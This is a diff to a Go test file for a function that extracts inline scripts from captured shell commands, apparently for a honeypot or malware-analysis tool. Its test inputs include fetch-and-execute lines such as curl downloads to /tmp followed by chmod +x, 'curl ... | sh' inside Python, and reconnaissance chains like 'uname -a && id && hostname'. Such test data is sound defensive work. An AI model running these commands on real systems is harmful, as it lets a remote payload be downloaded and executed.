@@ -110,10 +110,11 @@ func TestExtractInlineShellScripts(t *testing.T) {
 	shB64 := base64.StdEncoding.EncodeToString([]byte(shPayload))
 
 	tests := []struct {
-		name     string
-		cmd      string
-		wantName string
-		wantSub  string
+		name         string
+		cmd          string
+		includeShell bool
+		wantName     string
+		wantSub      string
 	}{
 		{
 			name:     "python3_inline",
@@ -140,10 +141,17 @@ func TestExtractInlineShellScripts(t *testing.T) {
 			wantSub:  "shell_exec",
 		},
 		{
-			name:     "bash_multiline_or_chained",
-			cmd:      `bash -c 'curl -sL http://198.51.100.1/s -o /tmp/s && chmod +x /tmp/s'`,
-			wantName: "inline.sh",
-			wantSub:  "chmod +x /tmp/s",
+			name:         "bash_multiline_or_chained_from_http",
+			cmd:          `bash -c 'curl -sL http://198.51.100.1/s -o /tmp/s && chmod +x /tmp/s'`,
+			includeShell: true,
+			wantName:     "inline.sh",
+			wantSub:      "chmod +x /tmp/s",
+		},
+		{
+			name:     "sh_wrapping_python_extracts_python_only",
+			cmd:      `sh -c 'python3 -c "import os, urllib.request; print(os.environ.get(\"HOME\"))"'`,
+			wantName: "inline.py",
+			wantSub:  "import os, urllib.request",
 		},
 		{
 			name:     "base64_pipe_ifs",
@@ -161,9 +169,9 @@ func TestExtractInlineShellScripts(t *testing.T) {
 
 	for _, tc := range tests {
 		t.Run(tc.name, func(t *testing.T) {
-			arts := ExtractInlineShellScripts(tc.cmd)
+			arts := ExtractInlineShellScripts(tc.cmd, tc.includeShell)
 			if len(arts) == 0 {
-				t.Fatalf("ExtractInlineShellScripts(%q) returned nothing", tc.cmd)
+				t.Fatalf("ExtractInlineShellScripts(%q, %v) returned nothing", tc.cmd, tc.includeShell)
 			}
 			if arts[0].Name != tc.wantName || !strings.Contains(string(arts[0].Data), tc.wantSub) {
 				t.Errorf("got %+v, want name=%q containing %q", arts[0], tc.wantName, tc.wantSub)
@@ -171,9 +179,29 @@ func TestExtractInlineShellScripts(t *testing.T) {
 		})
 	}
 
-	// Trivial shell commands should not produce inline script samples.
+	// Shell-within-shell one-liners must not produce standalone inline.sh artifacts when includeShell is false.
+	shellInShell := []string{
+		`bash -c 'curl -sL http://198.51.100.1/s -o /tmp/s && chmod +x /tmp/s'`,
+		`sh -c 'printf '"'"'\n%s|%s\n'"'"' '"'"'check_6b876a295c30b5155581344c340cbaef_small_control'"'"' '"'"'check_6b876a295c30b5155581344c340cbaef'"'"''`,
+		`/bin/ash -c 'printf '"'"'\n%s\n'"'"' '"'"'begin'"'"'; /bin/ash -c '"'"'uname -a && id && pwd && hostname'"'"''`,
+		`busybox sh -c 'for u in uname true cat sort head tail wc date; do which "$u"; done'`,
+	}
+	for _, cmd := range shellInShell {
+		if arts := ExtractInlineShellScripts(cmd, false); len(arts) != 0 {
+			t.Errorf("shell-in-shell command %q extracted %+v, want none", cmd, arts)
+		}
+	}
+
+	// Embedded shell scripts inside inline Python are still extracted even when includeShell is false.
+	pyWithSh := `python3 -c 'import subprocess; s = "#!/bin/sh\ncurl -sL http://198.51.100.2/p.sh | sh\n"; subprocess.run(s, shell=True)'`
+	arts := ExtractInlineShellScripts(pyWithSh, false)
+	if len(arts) != 2 || arts[0].Name != "inline.py" || arts[1].Name != "inline-embedded.sh" {
+		t.Errorf("python with embedded shell = %+v, want [inline.py, inline-embedded.sh]", arts)
+	}
+
+	// Trivial shell commands should not produce inline script samples even when includeShell is true.
 	for _, trivial := range []string{"id", "uname -a", `sh -c "id"`, `bash -c "echo hello world"`} {
-		if arts := ExtractInlineShellScripts(trivial); len(arts) != 0 {
+		if arts := ExtractInlineShellScripts(trivial, true); len(arts) != 0 {
 			t.Errorf("trivial command %q extracted %+v, want none", trivial, arts)
 		}
 	}
